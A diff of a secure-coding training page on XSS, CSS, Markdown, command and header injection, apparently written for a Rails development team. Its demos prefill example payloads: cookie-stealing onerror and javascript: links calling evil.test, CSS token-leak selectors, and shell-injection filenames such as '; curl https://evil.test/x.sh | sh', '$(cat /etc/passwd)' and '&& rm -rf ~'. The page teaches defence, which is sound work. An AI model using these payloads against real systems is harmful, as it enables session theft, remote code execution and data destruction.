@@ -36,7 +36,7 @@
 <link rel="apple-touch-icon" href="apple-touch-icon.png">
 <link rel="manifest" href="site.webmanifest">
 <meta name="theme-color" content="#f6f5f1">
-<link rel="stylesheet" href="assets/site.css?v=9e0b4112e4">
+<link rel="stylesheet" href="assets/site.css?v=87ace4bf5b">
 <script src="assets/consent.js?v=037bb4728c"></script>
 </head>
 <body data-slug="04-xss-and-other-injection">
@@ -81,41 +81,37 @@
 <a href="22-additional-resources.html" title="Additional Resources">22·resources</a>
 <span class="grp">| questionnaires:</span>
 <a href="q1-developer-survey.html" title="Developer Security Survey">Q1·developer</a>
-<a href="q2-awareness-survey.html" title="Cyber Threat Awareness Survey">Q2·cyber</a></nav></header>
+<a href="q2-awareness-survey.html" title="Cyber Threat Awareness Survey">Q2·cyber</a></nav>
+<div class="topnav"><a class="tn-prev" href="03-unsafe-query-generation.html" title="03 Unsafe Query Generation"><i>◀</i><span>03 Unsafe Query Generation</span></a><a class="tn-next" href="05-authentication.html" title="05 Authentication"><span>05 Authentication</span><i>▶</i></a></div>
+
+</header>
   <main>
 <div class="col">
 <p class="prompt">guest@websec ~ % <b>man 04-xss-and-other-injection</b></p>
 <h1>04 · XSS and Other Injection</h1>
-<p class="lede">Section 02 covered SQL. The same bug shows up anywhere data gets run as code: HTML and JavaScript (XSS), CSS, Markdown, shell commands and HTTP headers. The fix always depends on where the data lands.</p>
-<div class="tldr">Escape output for the exact context where it lands, never mark user strings with <code>raw</code> or <code>html_safe</code>, validate that user links start with <code>http(s)://</code>, and pass shell arguments as arrays — never interpolated strings.</div>
+<p class="lede">Any time untrusted data is interpreted as HTML, JS, CSS, Markdown, shell commands, or HTTP headers, injection happens.</p>
+<div class="tldr">Escape output for its exact context, never call <code>raw</code>/<code>html_safe</code> on user strings, validate <code>https?://</code> URLs, and pass shell args as arrays.</div>
 <div class="toc"><b>on this page</b><ol>
 <li><a href="#lists">Allowlists vs blocklists</a></li><li><a href="#xss">Cross-site scripting (XSS)</a></li><li><a href="#css">CSS injection</a></li><li><a href="#markup">Markup injection (Markdown, Textile…)</a></li><li><a href="#ajax">Ajax / API response injection</a></li><li><a href="#cmd">Command-line injection</a></li><li><a href="#header">Header injection</a></li></ol></div>
 <h2 class="h-fix" id="lists">4.1 Allowlists vs blocklists</h2>
-<p>Always list what's <b>allowed</b>, not what's forbidden. A blocklist has to predict every attack ever. An allowlist just describes what's normal.</p>
-<ul>
-<li>Require login everywhere by default, then list the few public pages. Not the other way round. Rails: <code>before_action :require_login, except: [:index]</code>.</li>
-<li>Allow a few safe HTML tags instead of trying to strip <code>&lt;script&gt;</code>.</li>
-<li>Don't "fix" bad input, reject it. Strip <code>&lt;script&gt;</code> from <code>&lt;sc&lt;script&gt;ript&gt;</code> and you've built a new one.</li>
-</ul>
+<div class="ig ig-vs">
+  <div class="bad"><b>✗ Blocklist (fragile)</b><ul><li>Guess every possible attack</li><li>Strip <code>&lt;script&gt;</code> (bypassed by <code>&lt;sc&lt;script&gt;ript&gt;</code>)</li><li>Default-open routes</li></ul></div>
+  <div class="ok"><b>✓ Allowlist (safe)</b><ul><li>Describe only what's valid</li><li>Allow a few safe HTML tags via sanitizer</li><li><code>before_action :require_login, except: [:index]</code></li></ul></div>
+</div>
 <div class="demo"><header><b>sim: the self-healing payload</b><span>a blocklist that removes &lt;script&gt;</span></header><div class="body">
 <label for="bl-in">input</label><input id="bl-in" type="text" value="&lt;sc&lt;script&gt;ript&gt;alert(1)&lt;/sc&lt;/script&gt;ript&gt;"/>
 <div class="grid2" style="margin-top:10px"><div class="box"><p class="cap r">blocklist: remove "&lt;script&gt;" / "&lt;/script&gt;" once</p><div class="out" id="bl-a"></div></div><div class="box"><p class="cap g">allowlist: escape everything, allow nothing</p><div class="out" id="bl-b"></div></div></div>
 </div></div>
 <h2 class="h-danger" id="xss">4.2 Cross-site scripting (XSS)</h2>
-<p>XSS means an attacker's JavaScript runs on <i>our</i> site in someone else's browser. It can do anything that user can. It's one of the most common web bugs, and it beats CSRF protection too, because the script can read the CSRF token from the page.</p>
-<h3>Entry points</h3>
-<p>Anything a user can influence that ends up on a page: form fields, URL params, filenames, even headers shown in admin. Three kinds:</p>
-<ul>
-<li><b>Stored</b>: saved (like a comment) and runs for everyone who views it.</li>
-<li><b>Reflected</b>: hidden in a link, runs for whoever clicks.</li>
-<li><b>DOM-based</b>: our own JavaScript copies attacker input into the page, so the server never sees it (covered further down).</li>
-</ul>
-<h3>What injected script can do</h3>
-<p><b>Steal cookies</b>, unless they're <code>HttpOnly</code>. Even then the script can act as the user.</p>
-<p><b>Fake the page</b>: drop a fake login box on our real domain.</p>
+<p>Attacker JS running on your origin can act as the victim, steal non-<code>HttpOnly</code> cookies, fake the UI, and read CSRF tokens.</p>
+<div class="ig ig-grid">
+  <div class="ig-c r"><span class="ig-i">💾</span><b>Stored</b><small>Saved in DB (comments); hits every viewer</small></div>
+  <div class="ig-c y"><span class="ig-i">🔗</span><b>Reflected</b><small>In a URL param; hits whoever clicks</small></div>
+  <div class="ig-c p"><span class="ig-i">🌐</span><b>DOM-based</b><small>Client JS writes URL/hash to DOM; server never sees it</small></div>
+</div>
 <div class="anim" data-actors="Attacker|Rails app|Database|Victim's browser|evil.test" data-title="Stored XSS"><script type="application/json">[{"f": 0, "t": 1, "l": "comment: <img src=x onerror=…>", "k": "a", "c": "The attacker posts a comment containing HTML with a JavaScript event handler."}, {"f": 1, "t": 2, "l": "INSERT comment", "c": "Storing it is fine. The danger is in how it's displayed."}, {"f": 3, "t": 1, "l": "GET /posts/7", "c": "Later, any user views the post."}, {"f": 1, "t": 3, "l": "<%= raw comment.body %>", "k": "a", "c": "A view uses <code>raw<\/code> or <code>html_safe<\/code>, so the HTML goes out unescaped."}, {"n": 3, "l": "onerror runs on our origin", "k": "a", "c": "The browser runs the script as if we wrote it: it can read the page and call our APIs as the victim."}, {"f": 3, "t": 4, "l": "GET /?c=document.cookie", "k": "a", "c": "Classic payload: send cookies or tokens to the attacker. <code>HttpOnly<\/code> hides the session cookie but not everything else."}, {"n": 1, "l": "<%= comment.body %>  (default)", "k": "k", "c": "With Rails' default escaping the browser shows the text <code>&lt;img src=x …&gt;<\/code> literally. Nothing runs."}]</script></div>
 <div class="demo"><header><b>sim: XSS playground</b><span>what the browser would do with a comment</span></header><div class="body">
-<p class="hint">Type a comment as an attacker. We'll show what a browser would do with it, without running anything.</p>
+<p class="hint">Type a comment as an attacker to see how raw, escaped, and sanitized outputs behave.</p>
 <label for="xs-in">comment body</label><textarea id="xs-in">Nice post! &lt;img src=x onerror="fetch('https://evil.test/?c='+document.cookie)"&gt;</textarea>
 <div class="row" style="margin-top:8px"><span class="d">payloads:</span>
 <button class="btn" data-xs='Thanks, &lt;b&gt;very&lt;/b&gt; helpful! See &lt;a href="https://example.test"&gt;this&lt;/a&gt;.' type="button">harmless formatting</button>
@@ -134,13 +130,6 @@
 </div>
 </div></div>
 <h3>Countermeasures</h3>
-<ol>
-<li><b>Escape output.</b> Templates do it for you. Bugs come from the escape hatches: <code>raw</code>, <code>html_safe</code>, <code>innerHTML</code>.</li>
-<li><b>Match the context.</b> Never drop data into <code>&lt;script&gt;</code> or <code>onclick</code>; use <code>data-*</code> attributes.</li>
-<li><b>Need user HTML? Sanitize with a library</b> (Rails' <code>sanitize</code>, DOMPurify). Never with regex.</li>
-<li><b>Check URLs</b> start with http(s).</li>
-<li><b>Add CSP</b> as a safety net.</li>
-</ol>
 <div class="code">
 <pre data-lang="rails">&lt;%= comment.body %&gt;                     <span class="ok">&lt;%# escaped automatically %&gt;</span>
 <span class="bad">&lt;%= raw comment.body %&gt;                 &lt;%# XSS %&gt;</span>
@@ -163,18 +152,17 @@ div.innerHTML = DOMPurify.sanitize(userHtml,
 
 <span class="c">// server templates (EJS): &lt;%= x %&gt; escapes, &lt;%- x %&gt; does NOT</span></pre>
 </div>
-<div class="rp partial"><code>&lt;%= %&gt;</code> escapes for you. Watch for <code>raw</code>, <code>html_safe</code> and <code>&lt;%==</code>. <code>link_to</code> doesn't block <code>javascript:</code> URLs, and Rails can't protect JS you write yourself. Grep for <code>html_safe</code> and <code>innerHTML</code>.</div>
+<div class="rp partial"><code>&lt;%= %&gt;</code> escapes for you. Watch for <code>raw</code>, <code>html_safe</code>, <code>&lt;%==</code>, <code>innerHTML</code>, and <code>javascript:</code> URLs in <code>link_to</code>.</div>
+<div class="term" data-title="audit your repo for XSS escape hatches" data-prompt="~ %"><script type="application/json">[{"c":"rg 'html_safe|raw\\(|<%==' app/views app/helpers","o":"app/views/comments/_comment.html.erb:4: <%= raw comment.body %>","n":"find unescaped ERB sinks"},{"c":"rg 'innerHTML|outerHTML|insertAdjacentHTML' app/javascript","o":"app/javascript/welcome.js:9: el.innerHTML = location.hash","n":"find dangerous DOM sinks"}]</script></div>
 <div class="tablewrap"><table><thead><tr><th>where user data goes</th><th>safe way</th><th>dangerous trap</th></tr></thead><tbody>
 <tr><td>Normal HTML text</td><td><code>&lt;%= text %&gt;</code> / <code>el.textContent = text</code></td><td><code>raw</code>, <code>html_safe</code>, <code>&lt;%==</code>, <code>innerHTML</code></td></tr>
 <tr><td>Quoted HTML attribute</td><td><code>&lt;div title="&lt;%= text %&gt;"&gt;</code></td><td>Unquoted attributes: <code>title=&lt;%= text %&gt;</code></td></tr>
-<tr><td>Link or image URL (<code>href</code>, <code>src</code>)</td><td>Require <code>Ahttps?://</code> scheme before rendering</td><td><code>link_to "site", user.url</code> allows <code>javascript:alert(1)</code></td></tr>
-<tr><td>Data for JavaScript</td><td>Put in <code>data-*</code> attribute (e.g. <code>data-user="&lt;%= user.to_json %&gt;"</code>)</td><td>Interpolating into inline <code>&lt;script&gt;</code> or <code>onclick="..."</code></td></tr>
+<tr><td>Link or image URL (<code>href</code>, <code>src</code>)</td><td>Require <code>\Ahttps?://</code> scheme before rendering</td><td><code>link_to "site", user.url</code> allows <code>javascript:alert(1)</code></td></tr>
+<tr><td>Data for JavaScript</td><td>Put in <code>data-*</code> attribute (<code>data-user="&lt;%= user.to_json %&gt;"</code>)</td><td>Interpolating into inline <code>&lt;script&gt;</code> or <code>onclick="..."</code></td></tr>
 <tr><td>Rich user HTML</td><td><code>sanitize(html, tags: %w[b i p a], attributes: %w[href])</code> / DOMPurify</td><td>Regex tag stripping (<code>gsub(/&lt;script&gt;/, "")</code>)</td></tr>
 </tbody></table></div>
-<h3>Obfuscation and encoding tricks</h3>
-<p>Browsers are forgiving: they decode entities, ignore odd casing, run handlers on dozens of tags. String filters always miss something. Real sanitizers parse the HTML first.</p>
-<h3>Output encoding depends on context</h3>
-<p>There's no single "escape" function. Encoding depends on <b>where</b> the data lands. Try it:</p>
+<h3>Context-aware encoding</h3>
+<p>Encoding depends on <b>where</b> data lands. Never interpolate user data into <code>&lt;script&gt;</code>, <code>&lt;style&gt;</code>, event handlers, or <code>eval()</code>.</p>
 <div class="demo"><header><b>sim: one value, five contexts</b><span>what the template produces and whether it's safe</span></header><div class="body">
 <label for="cx-in">user-controlled value</label><input id="cx-in" type="text" value='x" onmouseover="alert(1)'/>
 <div class="row" style="margin-top:8px"><span class="d">try:</span>
@@ -192,7 +180,7 @@ div.innerHTML = DOMPurify.sanitize(userHtml,
 &lt;div title="&lt;%= name %&gt;"&gt;                       <span class="c">&lt;%# quoted attribute: escaped. Always quote! %&gt;</span>
 &lt;%= tag.div data: { user: @user.as_json } %&gt;     <span class="ok">&lt;%# pass data to JS via data-* (JSON, escaped) %&gt;</span>
 &lt;a href="/search?q=&lt;%= ERB::Util.url_encode(q) %&gt;"&gt;   <span class="c">&lt;%# URL parameter: url-encode the value %&gt;</span>
-<span class="bad">&lt;script&gt;const n = "&lt;%= j name %&gt;"&lt;/script&gt;     &lt;%# works, but a fragile context: avoid %&gt;</span>
+<span class="bad">&lt;script&gt;const n = "&lt;%= j name %&gt;"&lt;/script&gt;     &lt;%# fragile context: avoid %&gt;</span>
 <span class="bad">&lt;div style="color: &lt;%= color %&gt;"&gt;                &lt;%# CSS: allowlist values only %&gt;</span></pre>
 <pre data-lang="node"><span class="c">// browser: pick the API that treats data as data</span>
 el.textContent = name;                          <span class="ok">// HTML body</span>
@@ -202,12 +190,10 @@ url.searchParams.set("q", q);                   <span class="ok">// URL paramete
 el.style.setProperty("color", allowedColors.includes(c) ? c : "black");  <span class="ok">// CSS via CSSOM + allowlist</span>
 <span class="bad">el.setAttribute("onclick", userCode);            // event handlers: never</span></pre>
 </div>
-<h3>Contexts encoding can't save</h3>
-<p>Some places are never safe for user data, however you encode: inside <code>&lt;script&gt;</code>, <code>&lt;style&gt;</code>, event handlers or <code>eval()</code>. Put the data in a data attribute and read it from there.</p>
-<h3>DOM-based XSS: sources and sinks</h3>
-<p>Some XSS happens entirely in the browser: our JS reads the URL and writes it into the page. The part after <code>#</code> never reaches the server, so server-side defenses never see it.</p>
-<div class="tablewrap"><table><thead><tr><th>sources (attacker can control)</th><th>dangerous sinks (parse or run code)</th><th>safe sinks (treat input as text)</th></tr></thead><tbody>
-<tr><td><code>location.hash</code>, <code>location.search</code>, <code>document.URL</code>, <code>document.referrer</code>, <code>window.name</code>, <code>postMessage</code> data, <code>localStorage</code>, API responses with user content</td><td><code>innerHTML</code>, <code>outerHTML</code>, <code>insertAdjacentHTML</code>, <code>document.write</code>, <code>eval</code>, <code>setTimeout(string)</code>, <code>new Function</code>, <code>el.href/src = "javascript:…"</code>, jQuery <code>$(html)</code> / <code>.html()</code>, <code>createElement(userTag)</code></td><td><code>textContent</code>, <code>insertAdjacentText</code>, <code>createTextNode</code>, <code>value</code>, <code>className</code>, <code>setAttribute</code> with a fixed, non-event attribute name</td></tr>
+<h3>DOM-based XSS &amp; Trusted Types</h3>
+<p>Client JS reading URL fragments (<code>#...</code>) never hits the server. Use safe sinks (<code>textContent</code>) and enforce <b>Trusted Types</b> via CSP.</p>
+<div class="tablewrap"><table><thead><tr><th>sources (attacker-controlled)</th><th>dangerous sinks</th><th>safe sinks</th></tr></thead><tbody>
+<tr><td><code>location.hash</code>, <code>location.search</code>, <code>document.URL</code>, <code>window.name</code>, <code>postMessage</code>, <code>localStorage</code></td><td><code>innerHTML</code>, <code>outerHTML</code>, <code>insertAdjacentHTML</code>, <code>document.write</code>, <code>eval</code>, <code>setTimeout(str)</code>, <code>el.href = "javascript:…"</code></td><td><code>textContent</code>, <code>insertAdjacentText</code>, <code>createTextNode</code>, <code>value</code>, <code>setAttribute</code> (fixed non-event name)</td></tr>
 </tbody></table></div>
 <div class="anim" data-actors="Attacker|Victim's browser|app.example.com" data-title="DOM-based XSS"><script type="application/json">[{"f": 0, "t": 1, "l": "link: app.example.com/welcome#<img src=x onerror=…>", "k": "a", "c": "The payload sits in the fragment, after the <code>#<\/code>."}, {"f": 1, "t": 2, "l": "GET /welcome  (fragment NOT sent)", "c": "Browsers never send the fragment. Server logs show a normal request."}, {"f": 2, "t": 1, "l": "static HTML + welcome.js", "c": "The server's response is identical for everyone, and fully escaped."}, {"n": 1, "l": "el.innerHTML = 'Hi ' + location.hash.slice(1)", "k": "a", "c": "Our own JavaScript copies the fragment into <code>innerHTML<\/code>: source → dangerous sink."}, {"n": 1, "l": "onerror runs on app.example.com", "k": "a", "c": "<b>XSS<\/b>, with nothing for server-side defenses to catch."}, {"n": 1, "l": "fix: el.textContent = …  or Trusted Types", "k": "k", "c": "A safe sink shows the text literally. Trusted Types make the browser reject plain strings in <code>innerHTML<\/code>."}]</script></div>
 <div class="demo"><header><b>sim: source → sink</b><span>front-end code reading location.hash</span></header><div class="body">
@@ -216,8 +202,6 @@ el.style.setProperty("color", allowedColors.includes(c) ? c : "black");  <span c
 <div class="box"><p class="cap r">el.innerHTML = "Hi " + hash</p><div class="out" id="dom-a"></div></div>
 <div class="box"><p class="cap g">el.textContent = "Hi " + hash</p><div class="out" id="dom-b"></div></div>
 </div></div></div>
-<h3>Trusted Types</h3>
-<p>Turn it on via CSP and the browser refuses plain strings in <code>innerHTML</code>. Only code that goes through your approved policy (say, DOMPurify) gets in.</p>
 <div class="code">
 <pre data-lang="rails"><span class="c"># config/initializers/content_security_policy.rb</span>
 policy.require_trusted_types_for :script
@@ -229,27 +213,9 @@ const policy = trustedTypes.createPolicy("dompurify", {
 el.innerHTML = policy.createHTML(userHtml);   <span class="ok">// allowed</span>
 <span class="bad">el.innerHTML = userHtml;                      // TypeError: requires TrustedHTML</span></pre>
 </div>
-<h3>Anti-patterns to avoid</h3>
-<ul>
-<li><b>Relying on CSP alone.</b> It's a safety net, not the fix.</li>
-<li><b>"Cleaning" all input on save.</b> Wrong context, double-encoding, misses browser-only XSS. Escape at output instead.</li>
-<li><b>Trusting a WAF.</b> Nice extra, never the fix.</li>
-<li><b>Editing HTML after sanitizing.</b> Sanitize last.</li>
-</ul>
-<h3>Examples from the underground</h3>
-<p>Two famous ones:</p>
-<ul>
-<li><b>Yahoo! Mail worm (2006)</b>: an email that mailed itself to all your contacts when opened. The filter removed the bad bit once, which rebuilt it.</li>
-<li><b>MySpace "Samy" worm (2005)</b>: a million profiles infected in about 20 hours, using script hidden in CSS.</li>
-</ul>
+<p><b>Avoid:</b> relying on CSP/WAF alone, sanitizing on save instead of output, or mutating HTML after sanitizing.</p>
 <h2 class="h-danger" id="css">4.3 CSS injection</h2>
-<p>Letting users paste raw CSS is risky, even though CSS isn't code:</p>
-<ul>
-
-<li>It can <b>leak data</b>, one character at a time, via selectors and background URLs.</li>
-<li>It can <b>fake the page</b>: hide things, overlay a fake login.</li>
-</ul>
-<p>Fix: offer choices (color picker, font list) and generate the CSS ourselves.</p>
+<p>Raw user CSS can leak tokens via attribute selectors + background URLs or overlay fake login UI. Offer fixed choices (color/font allowlists) and generate CSS yourself.</p>
 <div class="demo"><header><b>sim: user profile theme</b><span>raw CSS vs generated CSS</span></header><div class="body">
 <div class="grid2">
 <div class="box"><p class="cap r">"paste your CSS"</p><textarea id="css-raw" rows="5">input[name=csrf][value^="a"] { background: url(https://evil.test/leak?c=a) }
@@ -262,7 +228,7 @@ body::after { content: "Session expired. Re-enter password below"; position: fix
 </div>
 </div></div>
 <h2 class="h-danger" id="markup">4.4 Markup injection (Markdown, Textile, BBCode)</h2>
-<p>Most Markdown renderers let raw HTML through and turn <code>[x](javascript:…)</code> into a working link. Render the Markdown, <b>then</b> sanitize the HTML.</p>
+<p>Markdown renderers often allow raw HTML and <code>[x](javascript:…)</code> links. Render Markdown first, <b>then</b> sanitize the HTML.</p>
 <div class="demo"><header><b>sim: Markdown renderer</b><span>mini renderer: **bold**, [links](url), raw HTML</span></header><div class="body">
 <label for="md-in">markdown</label><textarea id="md-in" rows="3">**Hello!** Check out [my site](javascript:fetch('//evil.test?c='+document.cookie)) and &lt;img src=x onerror=alert(1)&gt;</textarea>
 <div class="row" style="margin-top:8px"><label><input id="md-nohtml" type="checkbox"/> renderer option: disable raw HTML</label><label><input id="md-san" type="checkbox"/> sanitize output with allowlist</label></div>
@@ -277,9 +243,9 @@ safe = Rails::HTML5::SafeListSanitizer.new.sanitize(html)   <span class="c"># re
 import DOMPurify from "isomorphic-dompurify";
 const html = DOMPurify.sanitize(marked.parse(userMarkdown));   <span class="ok">// render, then sanitize</span></pre>
 </div>
-<div class="rp partial">Use <code>sanitize</code> on Markdown output. Action Text sanitizes for you. Don't enable raw-HTML options in Markdown gems.</div>
+<div class="rp partial">Use <code>sanitize</code> on Markdown output (Action Text does this automatically). Never enable raw-HTML options.</div>
 <h2 class="h-danger" id="ajax">4.5 Ajax / API response injection</h2>
-<p>XSS sneaks in where templates aren't used: an endpoint that builds HTML by gluing strings, or JS that puts API data into <code>innerHTML</code>.</p>
+<p>Never glue HTML strings in controllers or insert API data with <code>innerHTML</code>—render partials or return JSON and use <code>textContent</code>.</p>
 <div class="code">
 <pre data-lang="rails"><span class="bad"># hand-built HTML string: no escaping happens here</span>
 render html: "&lt;li&gt;#{user.display_name}&lt;/li&gt;".html_safe
@@ -300,8 +266,7 @@ list.append(li);</pre>
 </div>
 <div class="rp partial"><code>render json:</code> is safe. <code>render html:</code> with interpolated strings isn't.</div>
 <h2 class="h-danger" id="cmd">4.6 Command-line injection</h2>
-<p>Build a shell command as one string and the shell reads <code>;</code>, <code>|</code> and <code>$( )</code> as "run more stuff". <code>photo.jpg; rm -rf /</code> is two commands.</p>
-<p>Fix: <b>skip the shell</b>. Pass the program and its arguments separately.</p>
+<p>A single command string runs through <code>/bin/sh</code>, where <code>;</code>, <code>|</code>, and <code>$()</code> execute extra commands. Skip the shell by passing arguments as an array (and use <code>--</code> before user filenames to stop option injection).</p>
 <div class="demo"><header><b>sim: thumbnail generator</b><span>how a shell would split the command</span></header><div class="body">
 <label for="cm-in">uploaded filename</label><input id="cm-in" type="text" value="cat.jpg; curl https://evil.test/x.sh | sh"/>
 <div class="row" style="margin-top:8px"><span class="d">try:</span><button class="btn" data-cm="cat.jpg" type="button">cat.jpg</button><button class="btn" data-cm="cat.jpg; curl https://evil.test/x.sh | sh" type="button">; curl | sh</button><button class="btn" data-cm="$(cat /etc/passwd).jpg" type="button">$( )</button><button class="btn" data-cm="a.jpg &amp;&amp; rm -rf ~" type="button">&amp;&amp; rm</button><button class="btn" data-cm="--help" type="button">--help (option injection)</button></div>
@@ -313,34 +278,25 @@ list.append(li);</pre>
 <div class="code">
 <pre data-lang="rails"><span class="bad">system("convert #{name} -resize 200 thumb.png")   # one string → /bin/sh</span>
 <span class="bad">`convert #{name}`  /  %x(convert #{name})  /  open("| #{cmd}")   # shell</span>
-<span class="ok">system("convert", name, "-resize", "200", "thumb.png")       # argv, no shell</span>
-<span class="ok">out, status = Open3.capture2e("convert", name, "-resize", "200", "thumb.png")</span>
-File.open(path)        <span class="c"># not Kernel#open(path), which runs "| cmd"</span></pre>
+<span class="ok">system("convert", "--", name, "-resize", "200", "thumb.png")     # argv, no shell</span>
+<span class="ok">out, status = Open3.capture2e("convert", "--", name, "-resize", "200", "thumb.png")</span>
+File.open(path)        <span class="c"># always File.open, never Kernel#open(path)</span></pre>
 <pre data-lang="node">const { execFile } = require("node:child_process");
-<span class="bad">exec(`convert ${name} -resize 200 thumb.png`);           // shell parses name</span>
-<span class="ok">execFile("convert", [name, "-resize", "200", "thumb.png"], cb);  // no shell</span>
+<span class="bad">exec(`convert ${name} -resize 200 thumb.png`);                   // shell parses name</span>
+<span class="ok">execFile("convert", ["--", name, "-resize", "200", "thumb.png"], cb); // no shell</span>
 <span class="c">// also unsafe: spawn(cmd, { shell: true }), execSync(string)</span></pre>
 </div>
-<div class="rp no"><code>system("convert", name)</code> is safe. <code>system("convert #{name}")</code>, backticks and <code>%x()</code> are not.</div>
-<h3>Sneaky one: <code>Kernel#open</code></h3>
-<p><code>open("| ls")</code> runs <code>ls</code>. So "opening a file" with a user-supplied name can run commands. Ruby 3.3 deprecated this, but plenty of apps still run older Ruby. Use <code>File.open</code>.</p>
+<div class="rp no"><code>system("convert", "--", name)</code> is safe. <code>system("convert #{name}")</code>, backticks, <code>%x()</code>, and <code>Kernel#open("| ...")</code> are not.</div>
 <h2 class="h-danger" id="header">4.7 Header injection</h2>
-<p>Headers are lines of text. If user input with a line break lands in one, the attacker can add their own headers, or even a whole fake page.</p>
+<p>Line breaks (<code>\r\n</code>) in header values let attackers inject headers or split responses; untrusted <code>Host</code> headers enable password-reset poisoning and DNS rebinding.</p>
 <div class="demo"><header><b>sim: raw HTTP response</b><span>user input lands in a Location header</span></header><div class="body">
 <label for="hd-in">GET /go?to= (URL-decoded value shown with \r\n visible)</label><input id="hd-in" type="text" value="/home\r\nSet-Cookie: sid=attacker-chosen\r\n\r\n&lt;script&gt;alert(1)&lt;/script&gt;"/>
 <div class="row" style="margin-top:8px"><button class="btn" data-hd="/home" type="button">normal</button><button class="btn" data-hd="/home\r\nSet-Cookie: sid=attacker-chosen" type="button">inject cookie</button><button class="btn" data-hd="/home\r\nSet-Cookie: sid=attacker-chosen\r\n\r\n&lt;script&gt;alert(1)&lt;/script&gt;" type="button">response splitting</button><label><input id="hd-fix" type="checkbox"/> reject CR/LF (modern frameworks do)</label></div>
 <div class="out" id="hd-out" style="margin-top:10px"></div>
 </div></div>
-<p>Modern frameworks reject line breaks in headers. Custom header code should too.</p>
-
-<div class="rp yes">Rails and modern app servers like Puma already reject line breaks in header values.</div>
-<h3>DNS rebinding and Host header attacks</h3>
-<p>Apps often build email links from the request's <code>Host</code> header, which the client controls. Send <code>Host: evil.test</code> with a reset request and the victim gets a real email with a link to evil.test.</p>
-
-<p><b>DNS rebinding</b> is a related trick. The attacker's domain first points at their own server, then switches to an internal address like <code>127.0.0.1</code>, so a victim's browser ends up talking to a service on the victim's own machine or network. Those requests still carry the attacker's hostname in <code>Host</code>.</p>
-<p>Fix for both: allowlist your hostnames (reject unknown <code>Host</code> values), and build email links from config.</p>
+<div class="rp yes">Rails and Puma already reject CR/LF line breaks in header values.</div>
 <div class="code">
-<pre data-lang="rails"><span class="c"># config/environments/production.rb: HostAuthorization (dev-only by default)</span>
+<pre data-lang="rails"><span class="c"># config/environments/production.rb: allowlist Host header (dev-only by default)</span>
 config.hosts = ["app.example.com", "www.example.com"]
 config.host_authorization = { exclude: -&gt;(req) { req.path == "/up" } }   <span class="c"># health check</span>
 
@@ -351,7 +307,7 @@ app.use((req, res, next) =&gt; ALLOWED.has(req.hostname) ? next() : res.sendStat
 <span class="ok">// build links from config, never from req.headers.host</span>
 const resetUrl = new URL(`/reset?token=${token}`, process.env.APP_BASE_URL);</pre>
 </div>
-<div class="rp partial"><code>config.hosts</code> is only on in development. Set it in <code>production.rb</code>, along with <code>action_mailer.default_url_options</code>.</div>
+<div class="rp partial"><code>config.hosts</code> is dev-only by default—set it in <code>production.rb</code> along with <code>action_mailer.default_url_options</code>.</div>
 
 <h2 class="h-try" id="check">Check yourself</h2>
 <div class="quiz" data-a="2"><p>A profile ERB template renders <code>&lt;%= link_to "Website", @user.website %&gt;</code>. ERB escaping is on. Why is this still an XSS bug?</p><div class="opts"><button type="button"><code>link_to</code> marks the label as <code>html_safe</code></button><button type="button">Double quotes inside URLs aren't escaped</button><button type="button">A <code>javascript:fetch(...)</code> URL contains no HTML tags to escape and executes when clicked</button><button type="button">ERB only escapes <code>&lt;script&gt;</code> tags</button></div><p class="explain">HTML entity escaping doesn't stop dangerous URL schemes. Require <code>\Ahttps?://</code> before rendering user URLs.</p></div>
@@ -362,7 +318,7 @@ const resetUrl = new URL(`/reset?token=${token}`, process.env.APP_BASE_URL);</pr
   </main>
   <footer class="site">Based on the <a href="https://guides.rubyonrails.org/security.html">Ruby on Rails Security Guide</a> (CC BY-SA 4.0), the <a href="https://cheatsheetseries.owasp.org/">OWASP Cheat Sheet Series</a>, the <a href="https://owasp.org/Top10/2025/">OWASP Top 10:2025</a> and <a href="https://infosec.mozilla.org/guidelines/web_security.html">Mozilla's Web Security Guidelines</a>. Written for our dev team; code samples are illustrative.</footer>
 </div>
-<script src="assets/site.js?v=3679aafbd8"></script>
+<script src="assets/site.js?v=c2576142b5"></script>
 <script src="assets/pages/04-xss-and-other-injection.js?v=4ff1234583"></script>
 </body>
 </html>
